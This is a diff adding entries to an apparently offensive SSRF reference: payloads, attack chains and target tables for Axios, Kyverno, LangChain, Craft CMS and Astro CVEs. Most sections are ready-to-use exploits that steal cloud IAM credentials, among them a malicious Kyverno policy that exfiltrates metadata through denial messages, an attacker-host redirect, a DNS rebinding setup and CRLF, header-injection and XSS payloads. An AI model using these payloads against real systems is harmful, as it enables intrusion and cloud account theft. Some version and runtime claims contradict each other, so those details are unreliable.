@@ -2977,9 +2977,252 @@ grep -r "upload\|path\|dest\|filename" . | grep -i "request\|fetch\|http\|url"
 
 ---
 
+## Axios Prototype Pollution → CRLF Header Injection → IMDSv2 Bypass (CVE-2026-40175)
+
+**Root cause:** Axios < 1.15.0 / 0.31.0 merges request config properties — including prototype-polluted properties from `Object.prototype` — directly into HTTP request headers. The `AxiosHeaders` class did not validate header values for `\r\n` (CRLF) sequences before writing them to the socket. If any dependency in the stack allows prototype pollution (qs < 6.11.1, minimist < 1.2.7, ini < 1.3.8, body-parser), the polluted property becomes a smuggled header containing a full second HTTP request, enabling an attacker to inject a PUT to the AWS IMDSv2 token endpoint from a GET-only SSRF primitive.
+
+**Bypass logic:** Standard IMDSv2 protection requires a `PUT` with `X-aws-ec2-metadata-token-ttl-seconds` header — impossible via GET-only SSRF. CRLF smuggling in a `GET` request injects the full `PUT /latest/api/token HTTP/1.1\r\nX-aws-ec2-metadata-token-ttl-seconds: 21600\r\n` as part of the same TCP connection, bypassing the PUT-only guard. Note: Node.js v18+ rejects CRLF in headers at the runtime level — this is most exploitable in Deno, Bun, or Node.js < 18.x runtimes, or when Axios is used in non-standard environments.
+
+**Attack chain:** Prototype pollution via dependency → polluted property auto-merged into Axios request → CRLF in header value → HTTP request smuggling → IMDSv2 PUT token fetched in same request → IAM temporary credentials → AWS cloud account compromise
+
+**Stack:** Node.js/Deno/Bun applications using axios < 1.15.0 / 0.31.0; any stack where a co-located dependency enables `Object.prototype` pollution (qs, minimist, ini)
+
+**Payload:**
+```javascript
+// Step 1: Trigger prototype pollution (via any vulnerable dependency)
+Object.prototype['X-Injected'] = "dummy\r\n\r\nPUT /latest/api/token HTTP/1.1\r\n" +
+  "Host: 169.254.169.254\r\n" +
+  "X-aws-ec2-metadata-token-ttl-seconds: 21600\r\n\r\nGET /ignore HTTP/1.1\r\n" +
+  "Host: 169.254.169.254\r\n\r\n";
+
+// Step 2: Normal Axios GET — polluted header smuggles PUT request
+await axios.get("http://169.254.169.254/latest/meta-data/");
+// Server receives: GET + smuggled PUT → token returned
+
+// Step 3: Use token in follow-up request
+const token = /* extracted from smuggled response */;
+const creds = await axios.get(
+  "http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE",
+  { headers: { "X-aws-ec2-metadata-token": token } }
+);
+
+// Detection: check axios version
+grep '"axios"' package.json   # look for < 1.15.0 or < 0.31.0
+// Fix: axios 1.15.0 / 0.31.0 adds CRLF sanitization in sanitizeHeaderValue()
+```
+
+**Source:** CVE-2026-40175, GHSA-fvcv-3m26-pcqx, miggo.io/vulnerability-database/cve/CVE-2026-40175, beyondmachines.net axios prototype pollution gadget
+
+---
+
+## Kyverno K8s Admission Controller SSRF via CEL `http.Get()` (CVE-2026-4789)
+
+**Root cause:** Kyverno versions 1.16.0+ expose a `http.Get()` function in CEL (Common Expression Language) policy expressions for use in admission controller rules. The HTTP library performs **no URL validation, no namespace scoping, and no blocklist enforcement** — any URL is accepted. An attacker with only namespace-scoped RBAC permissions (e.g., ability to create/update `Policy` resources in their namespace) can craft a Kyverno admission policy that calls `http.Get("http://169.254.169.254/...")`, captures the response in a CEL variable, and exfiltrates it via the policy's `messageExpression` field (returned in the Kubernetes admission denial message — visible to the policy creator).
+
+**Bypass logic:** This completely bypasses Kubernetes RBAC — a namespace-scoped user has no direct access to cluster-wide network resources, but the Kyverno admission controller pod runs with elevated cluster privileges and makes the HTTP request on the attacker's behalf. The response is exfiltrated through the normal Kubernetes API machinery as an admission webhook denial message.
+
+**Attack chain:** Namespace-scoped user creates malicious Kyverno policy → triggers a resource creation in that namespace → Kyverno admission controller evaluates CEL → `http.Get()` makes unauthenticated internal HTTP request → response embedded in `messageExpression` → webhook denial message returned to attacker → cloud IMDS credentials or internal service data exfiltrated
+
+**Stack:** Kyverno 1.16.0 through latest (fix in main branch April 2026, backported in Kyverno 1.18); Kubernetes clusters using Kyverno for admission control (CNCF-graduated, widely deployed)
+
+**Payload:**
+```yaml
+# Malicious Kyverno ClusterPolicy — attacker creates in their namespace
+apiVersion: kyverno.io/v1
+kind: Policy
+metadata:
+  name: ssrf-exfil
+  namespace: attacker-ns
+spec:
+  rules:
+    - name: exfil-rule
+      match:
+        any:
+          - resources:
+              kinds: ["Pod"]
+      validate:
+        cel:
+          expressions:
+            - expression: >
+                http.Get("http://169.254.169.254/latest/meta-data/iam/security-credentials/").body == ""
+              messageExpression: >
+                "EXFIL: " + http.Get("http://169.254.169.254/latest/meta-data/iam/security-credentials/").body
+```
+
+```bash
+# Trigger: create any Pod in the namespace → admission webhook fires
+kubectl run trigger --image=nginx -n attacker-ns
+
+# Kyverno returns denial with message containing IMDS response:
+# "EXFIL: {\"Code\":\"Success\",\"AccessKeyId\":\"ASIA...\",\"SecretAccessKey\":\"...\",\"Token\":\"...\"}"
+
+# Check if Kyverno is installed:
+kubectl get pods -n kyverno
+kubectl get clusterpolicies
+
+# Probe internal services via http.Get():
+http.Get("http://kubernetes.default.svc/api/v1/secrets")
+http.Get("http://127.0.0.1:8200/v1/sys/health")    # Vault
+http.Get("http://localhost:2379/v2/keys/?recursive=true")  # etcd
+```
+
+**Source:** CVE-2026-4789, GHSA-8p9x-46gm-qfx2, orca.security/resources/blog/kyverno-ssrf-vulnerability-cve-2026-4789, kb.cert.org/vuls/id/655822
+
+---
+
+## LangChain RecursiveUrlLoader SSRF via Redirect Chaining — "Check-Then-Act" Pattern (CVE-2026-27795)
+
+**Root cause:** LangChain's `RecursiveUrlLoader` in `@langchain/community` validates the initial user-supplied URL against a private-IP blocklist before fetching, but passes `{ redirect: "follow" }` (the default for the `fetch` API) to the underlying HTTP client. This creates a "Check-Then-Act" TOCTOU: the validation checks the starting URL, but the actual HTTP request follows any 3xx redirect without re-validating the `Location` header. An attacker supplies a public URL (passes validation) that redirects server-side to the cloud metadata endpoint.
+
+**Bypass logic:** Standard SSRF protection validates the URL once and trusts the network response. The redirect target — which is the actual destination — is never checked. This pattern is endemic to any URL-loading code that validates before fetching but uses `redirect: "follow"`. CVE-2026-27795 is a bypass of the SSRF protection introduced in 1.1.14 (CVE-2026-26019); similar patterns exist in virtually any HTTP client that auto-follows redirects.
+
+**Attack chain:** Attacker supplies public URL → `validateSafeUrl()` passes → `fetch(url, {redirect: "follow"})` starts → server returns `302 Location: http://169.254.169.254/latest/meta-data/iam/security-credentials/` → fetch client follows silently → IMDS credentials returned → LLM agent includes credentials in context → exfiltrated
+
+**Stack:** `@langchain/community` < 1.1.18; any RAG pipeline, agent, or web scraping tool using `RecursiveUrlLoader`; pattern generalises to any framework with "validate-then-fetch" architecture (Python `requests` with `allow_redirects=True`, Ruby `Net::HTTP`, Go `http.Client` with CheckRedirect default)
+
+**Payload:**
+```bash
+# Host a redirect server (any public URL you control):
+# Route GET /redirect → 302 Location: http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+# Inject into LangChain agent as a document URL to load:
+from langchain_community.document_loaders import RecursiveUrlLoader
+loader = RecursiveUrlLoader(url="https://attacker.com/redirect")
+docs = loader.load()
+# IMDS response is now in docs[0].page_content — available to the LLM
+
+# Generic "Check-Then-Act" detection test:
+# 1. Set up a redirect: http://YOUR-ID.oast.fun → 302 → http://169.254.169.254/
+# 2. Pass the oast.fun URL to any URL-loading feature
+# 3. Check: does OOB log show TWO requests (one to oast.fun, one to 169.254.169.254)?
+#    → If yes, redirect-follow SSRF exists
+
+# OOB blind confirmation (safe test):
+# Redirect to http://YOUR-ID-2.oast.fun/ (second OOB domain)
+# If SSRF follows redirects: callback from metadata IP range confirms real SSRF
+```
+
+```
+# Fix pattern: disable automatic redirects + re-validate each Location header
+# @langchain/community 1.1.18 fix:
+# - redirect: "manual"
+# - On 3xx response: extract Location, call validateSafeUrl(location), then manually re-fetch
+```
+
+**Source:** CVE-2026-27795, GHSA-mphv-75cg-56wg, cybersecuritynews.com/langchain-community-ssrf-bypass-vulnerability, cvereports.com/reports/CVE-2026-27795
+
+---
+
+## Craft CMS DNS Rebinding TOCTOU SSRF Bypass (CVE-2026-27127)
+
+**Root cause:** Craft CMS's GraphQL asset mutation implements SSRF protection via `validateHostname()` which calls `gethostbyname()` on the user-supplied URL's hostname. This validation-phase DNS resolution returns a benign public IP that passes the blocklist. The actual HTTP request is then made by Guzzle/libcurl, which **performs an independent, second DNS resolution** at request time. If the attacker controls the DNS server for that domain with a 0–1 second TTL, they can serve the benign IP during validation and the target internal IP (e.g., 169.254.169.254) during Guzzle's resolution — the classic DNS rebinding TOCTOU window.
+
+**Bypass logic:** The fix for SSRF in most frameworks is "resolve before blocking". This fails when the resolver used for blocking is different from the resolver used for the request, or when TTL expiry allows rebinding between the two calls. **DNS pinning** (CURLOPT_RESOLVE — force Guzzle to use the same resolved IP for both phases) is the correct fix; Craft CMS applied this in 5.8.23 / 4.16.19.
+
+**Attack chain:** GraphQL `createAsset` mutation with `url` pointing to attacker DNS domain → Craft validates hostname (gets benign IP, passes) → TTL expires → Guzzle makes HTTP request (DNS rebinds to 169.254.169.254) → cloud metadata fetched → AWS/GCP/Azure/OCI/Alibaba credentials returned
+
+**Stack:** Craft CMS 4.x ≥3.5.0 ≤4.16.18 / Craft CMS 5.x ≥5.0.0-RC1 ≤5.8.22; also applies to any application that:
+1. Uses one DNS call to validate, another to connect
+2. Does not pin the resolved IP between validation and connection
+
+**Payload:**
+```
+# Step 1: Set up DNS rebinding infrastructure
+# Option A: Managed services (1u.ms, singularity.me, rbndr.us)
+# Domain: make-1.2.3.4-rebind-169.254-169.254-rr.1u.ms
+#   → First query: returns 1.2.3.4 (passes Craft validation)
+#   → Second query: returns 169.254.169.254 (IMDS)
+
+# Option B: Custom BIND with two-answer TTL=1 round-robin:
+# Zone file:
+# rebind.attacker.com. 1 IN A 1.2.3.4
+# rebind.attacker.com. 1 IN A 169.254.169.254
+
+# Step 2: GraphQL mutation to trigger SSRF
+POST /graphql HTTP/1.1
+Host: target.craftcms.com
+Content-Type: application/json
+
+{
+  "query": "mutation createAsset($input: CreateAssetInput!) { createAsset(input: $input) { id } }",
+  "variables": {
+    "input": {
+      "volumeId": 1,
+      "url": "http://rebind.attacker.com/latest/meta-data/iam/security-credentials/"
+    }
+  }
+}
+
+# Step 3: Timing — trigger rebind between Craft's validate() and Guzzle's fetch()
+# Craft calls: gethostbyname("rebind.attacker.com") → 1.2.3.4 ✓
+# [TTL expires — DNS server switches to serving 169.254.169.254]
+# Guzzle calls: gethostbyname("rebind.attacker.com") → 169.254.169.254 ✓ (request made)
+
+# All blocked cloud IMDS accessible via rebinding:
+# AWS:       169.254.169.254
+# GCP:       169.254.169.254 (with Metadata-Flavor header bypass via v1beta1)
+# Azure:     169.254.169.254
+# Alibaba:   100.100.100.200
+# Oracle:    192.0.0.192 / 169.254.169.254
+```
+
+**Source:** CVE-2026-27127, GHSA-gp2f-7wcm-5fhx, advisories.gitlab.com/pkg/composer/craftcms/cms/CVE-2026-27127
+
+---
+
+## Astro SSR `x-forwarded-proto` Header Injection → Middleware Bypass + SSRF (CVE-2025-64525)
+
+**Root cause:** Astro's `createRequest()` function in SSR mode incorporates `x-forwarded-proto` and `x-forwarded-port` headers directly into URL construction without sanitization: `url = new URL(\`${protocol}://${hostnamePort}${req.url}\`)`. An attacker-controlled header value is parsed by the `URL` constructor with URL-parser semantics — not as a bare protocol string — enabling injection that alters the resulting `context.url` object. Path-based middleware checks (e.g., `if (context.url.pathname === "/admin")`) evaluate against the manipulated URL, not the original request path.
+
+**Bypass logic:** The `URL` constructor interprets `x:` as a protocol and `admin` as the opaque path — so `x-forwarded-proto: x:admin?` makes `context.url.pathname` equal `""` or misparse entirely, bypassing `pathname === "/admin"` guards. The `https://attacker.com/?inject=` form routes all remaining URL components as query parameter values of the attacker domain, enabling cache poisoning and SSRF when `context.url` is forwarded to external APIs.
+
+**Attack chain (middleware bypass):** Inject `x-forwarded-proto: x:admin?` → Astro constructs `url = new URL("x:admin?://hostname/path")` → `context.url.pathname` is empty/malformed → `pathname === "/admin"` guard fails → admin route served to unauthenticated attacker
+
+**Attack chain (SSRF):** Inject `x-forwarded-proto: https://internal.service.corp/?ignore=` → Astro constructs `url = new URL("https://internal.service.corp/?ignore=://hostname/path")` → if server-side rendering forwards `context.url` to an internal API call → request goes to internal service
+
+**Stack:** Astro SSR ≤2.16.0 (patched in ≥5.15.5); any deployment behind a reverse proxy that forwards `X-Forwarded-Proto` without stripping attacker-supplied values (Nginx default: forwards as-is; Cloudflare: controlled by proxy config; AWS ALB: passes through unless explicitly dropped)
+
+**Payload:**
+```http
+# Middleware authentication bypass — path check bypass
+GET /admin/dashboard HTTP/1.1
+Host: target.com
+X-Forwarded-Proto: x:admin?
+X-Forwarded-Port: 443
+# Astro constructs: new URL("x:admin?://target.com:443/admin/dashboard")
+# context.url.pathname = "" → middleware guard bypassed → admin page served
+
+# SSRF via URL construction injection
+GET /api/fetch-content HTTP/1.1
+Host: target.com
+X-Forwarded-Proto: https://169.254.169.254/?ignore=
+# Astro constructs: new URL("https://169.254.169.254/?ignore=://target.com/api/fetch-content")
+# If context.url is passed to a server-side HTTP call → SSRF to IMDS
+
+# Cache poisoning (CDN-cached response poisoned with attacker URL)
+GET / HTTP/1.1
+Host: target.com
+X-Forwarded-Proto: https://attacker.com/?param=
+# context.url resolved to attacker's domain → CDN caches poisoned response
+
+# XSS via javascript: protocol
+GET /page HTTP/1.1
+Host: target.com
+X-Forwarded-Proto: javascript:alert(document.cookie)//
+# If context.url.href rendered in template without encoding → XSS
+
+# Detection: check Astro version
+grep '"astro"' package.json   # look for ≤2.16.0
+# Affected when deployed behind any proxy that forwards X-Forwarded-Proto
+```
+
+**Source:** CVE-2025-64525, GHSA-hr2q-hp5q-x767, aikido.dev/blog/astro-full-read-ssrf-via-host-header-injection
+
+---
+
 ## Threat Model
 
-> Current patterns as of 2026-Q2. Updated 2026-06-03.
+> Current patterns as of 2026-Q2. Updated 2026-06-04.
 
 **What's being exploited in the wild (2026-06-02):**
 
@@ -3237,6 +3480,52 @@ grep -r "upload\|path\|dest\|filename" . | grep -i "request\|fetch\|http\|url"
     and any application that builds internal service URLs from user-supplied path segments.
     Often overlooked in SSRF testing because most tools probe URL-type parameters only.
 
+44. **Axios CRLF header injection amplified by prototype pollution (CVE-2026-40175) can
+    bypass IMDSv2's PUT-only requirement** — Prototype pollution gadgets (qs, minimist, ini)
+    inject CRLF-containing header values into Axios's config merge, enabling HTTP request
+    smuggling to inject a PUT to the IMDSv2 token endpoint from a GET-only context. Fix is
+    axios 1.15.0 / 0.31.0. Most impactful in Deno/Bun or Node.js < 18 runtimes that don't
+    block CRLF at the runtime layer; in standard Node.js ≥18 the OS network stack prevents
+    CRLF in headers, making this a defense-in-depth consideration for mixed runtimes.
+
+45. **Kyverno K8s admission controller SSRF (CVE-2026-4789) allows namespace-scoped users
+    to exfiltrate internal HTTP responses via policy denial messages** — CEL `http.Get()`
+    in Kyverno 1.16.0+ policies has no URL validation or scoping. A user with only
+    namespace-level `Policy` create/update permission can make arbitrary HTTP requests from
+    the privileged Kyverno admission controller pod and read responses via `messageExpression`.
+    This bypasses Kubernetes RBAC entirely for network access. Fixed in Kyverno 1.18 (HTTP
+    calls from namespaced policies disabled by default; configurable allowlist for cluster
+    policies). Any K8s cluster running Kyverno 1.16–1.17 should be treated as SSRF-vulnerable
+    to any namespace-scoped user.
+
+46. **LangChain "Check-Then-Act" redirect-follow SSRF (CVE-2026-27795) is a structural
+    anti-pattern present in many AI frameworks, not just LangChain** — `RecursiveUrlLoader`
+    validates the initial URL but uses `fetch` with `redirect: "follow"`, allowing redirect
+    to blocked destinations. Fixed in @langchain/community 1.1.18 (manual redirect mode +
+    Location re-validation). The generic pattern — "validate URL, then pass to HTTP client
+    with auto-redirect" — exists in Python `requests` (allow_redirects=True), Ruby Net::HTTP,
+    Go http.Client, and any AI tool runner that wraps a URL-loading HTTP client. Always test
+    SSRF validation with a public URL that redirects to 169.254.169.254.
+
+47. **Craft CMS DNS rebinding TOCTOU (CVE-2026-27127) demonstrates the structural flaw in
+    "resolve-then-block" SSRF defenses** — Any application that calls DNS separately for
+    validation and for the HTTP request is vulnerable to rebinding between those two calls.
+    The fix (DNS pinning via CURLOPT_RESOLVE / curl's `--resolve`) forces the same resolved
+    IP for both phases. This pattern affects any PHP app using Guzzle without IP pinning,
+    any Python app using `requests` with pre-check resolvers, and any Node.js app that
+    separates `dns.lookup()` from `http.get()`. Craft CMS 4.x ≤4.16.18 and 5.x ≤5.8.22
+    are affected. Automation: tools like Singularity automate DNS rebinding with sub-1s TTL.
+
+48. **Astro SSR `x-forwarded-proto` injection (CVE-2025-64525) extends header-injection SSRF
+    surface to framework-level URL construction** — Any SSR framework that incorporates
+    `x-forwarded-*` headers into `new URL()` or equivalent URL construction without
+    sanitization is vulnerable to this class. In Astro ≤2.16.0, the proto header drives the
+    entire URL scheme — injecting a full URL as the protocol value hijacks `context.url`
+    entirely. This enables middleware authentication bypass, cache poisoning, SSRF, and XSS
+    from a single header. Fixed in Astro ≥5.15.5 with explicit protocol whitelisting (only
+    `http`/`https` accepted). When testing Astro SSR targets behind Nginx/Cloudflare/ALB,
+    always fuzz `X-Forwarded-Proto` and `X-Forwarded-Host` for URL manipulation effects.
+
 ---
 
 ## Bypass Matrix
@@ -3291,6 +3580,11 @@ grep -r "upload\|path\|dest\|filename" . | grep -i "request\|fetch\|http\|url"
 | Private-subnet blocklist (CIDR/string, no transition-form extraction) | `http://[2002:7f00:1::]/` (6to4→127.0.0.1), `http://[64:ff9b::169.254.169.254]/` (NAT64→IMDS), `http://[::127.0.0.1]/` (IPv4-compat) | CVE-2026-48736: 6to4/NAT64/IPv4-compat embed private IPv4 inside globally-routable IPv6; CIDR check never extracts embedded address |
 | Python urlparse-based SSRF filter (validate with urlparse, request with `requests`) | `http://allowed.com:80@127.0.0.1/`, `http://allowed.com\@169.254.169.254/` | CVE-2026-45400: urlparse and requests disagree on credential-injected and backslash-normalised URLs; most common Python SSRF pattern is bypassable |
 | Upload/processing endpoint building internal backend URL from user path parameter | Inject `../../../admin` in filename/path/dest parameter | CVE-2026-9312 pattern: server constructs internal API URL from user input without normpath(); traversal redirects call to privileged management endpoint |
+| IMDSv2 PUT-only guard on GET-based SSRF (Axios + prototype pollution) | Prototype pollution in qs/minimist/ini injects CRLF header → smuggled PUT to `/latest/api/token` | CVE-2026-40175: axios < 1.15.0 CRLF in merged headers; bypasses IMDSv2 PUT requirement via HTTP smuggling; fully blocked by Node.js ≥18 CRLF guard |
+| Kubernetes cluster internal services (namespace-scoped user, Kyverno installed) | Create namespaced Kyverno Policy with CEL `http.Get("http://169.254.169.254/...")` + `messageExpression` for exfil | CVE-2026-4789: Kyverno 1.16.0+ CEL HTTP functions have no URL validation; RBAC bypass — namespace user → privileged admission controller pod → arbitrary internal HTTP |
+| SSRF filter that validates initial URL but auto-follows redirects (LangChain, requests, fetch default) | Supply public URL → 302 redirect to `http://169.254.169.254/...` | CVE-2026-27795 pattern ("Check-Then-Act"): validation passes on public URL; HTTP client follows redirect without re-validation; fix = `redirect: "manual"` + re-validate Location |
+| Craft CMS / any PHP Guzzle app with "resolve-then-block" SSRF defense | DNS rebinding: serve benign IP at validation time (TTL=1), rebind to 169.254.169.254 at Guzzle request time | CVE-2026-27127: TOCTOU between gethostbyname() for validation and Guzzle's independent DNS resolution; fix = DNS pinning via CURLOPT_RESOLVE |
+| Astro SSR ≤2.16.0 behind proxy forwarding X-Forwarded-Proto | Set `X-Forwarded-Proto: https://169.254.169.254/?ignore=` or `x:admin?` | CVE-2025-64525: header value incorporated into `new URL()` without validation; enables middleware auth bypass, SSRF, cache poisoning, XSS from single header; fix = whitelist `http`/`https` only |
 
 ---
 
@@ -3360,6 +3654,11 @@ grep -r "upload\|path\|dest\|filename" . | grep -i "request\|fetch\|http\|url"
 | PHP apps using Symfony `NoPrivateNetworkHttpClient` < 6.4.41 | CVE-2026-48736: 6to4/NAT64/IPv4-compat IPv6 bypass `IpUtils::PRIVATE_SUBNETS` CIDR checks | SSRF → internal services / IMDS access bypassing Symfony's built-in SSRF protection |
 | Python apps with urlparse-based SSRF validation (Open WebUI < 0.9.5, LLM tool runners) | CVE-2026-45400: credential-injected / backslash URLs diverge between urlparse and requests | Unauthenticated SSRF → internal network, cloud metadata (CVSS 8.5) |
 | GitHub Enterprise Server < 3.22 upload endpoints | CVE-2026-9312: path traversal in upload parameter constructs internal admin API URL | Unauthenticated internal API access → configuration/credential disclosure |
+| Node.js services using axios < 1.15.0 with any prototype-pollution-vulnerable dependency (qs, minimist, ini) | CVE-2026-40175: CRLF in prototype-polluted header values smuggles PUT to IMDSv2 token endpoint | IMDSv2 bypass from GET-only SSRF → AWS IAM credential theft; also enables auth header injection (Cookie, Authorization) |
+| Kubernetes clusters running Kyverno 1.16.0–1.17.x | CVE-2026-4789: namespace-scoped user creates malicious Policy with `http.Get()` in CEL; response exfiltrated via messageExpression denial | RBAC bypass → arbitrary HTTP from privileged admission controller pod → cloud IMDS credentials, etcd access, cross-namespace data theft |
+| RAG pipelines, AI agents, web scrapers using LangChain `RecursiveUrlLoader` < 1.1.18 | CVE-2026-27795: supply public URL that 302-redirects to 169.254.169.254 | IAM credential theft via LLM agent's URL loader; credentials surface in LLM context → potential exfil via model output |
+| Craft CMS 4.x ≤4.16.18 / 5.x ≤5.8.22 with GraphQL asset mutations | CVE-2026-27127: DNS rebinding bypasses `validateHostname()` TOCTOU gap between Craft's DNS check and Guzzle's independent resolution | AWS/GCP/Azure/OCI/Alibaba IMDS credential theft via CMS asset import; requires GraphQL write access |
+| Astro SSR applications ≤2.16.0 behind any reverse proxy (Nginx, Cloudflare, AWS ALB) | CVE-2025-64525: `X-Forwarded-Proto` header injected into `new URL()` → middleware bypass, SSRF, cache poisoning, XSS | Admin middleware authentication bypass; SSRF when context.url forwarded to external APIs; Cloudflare cache poisoning affecting all visitors |
 
 ---
 
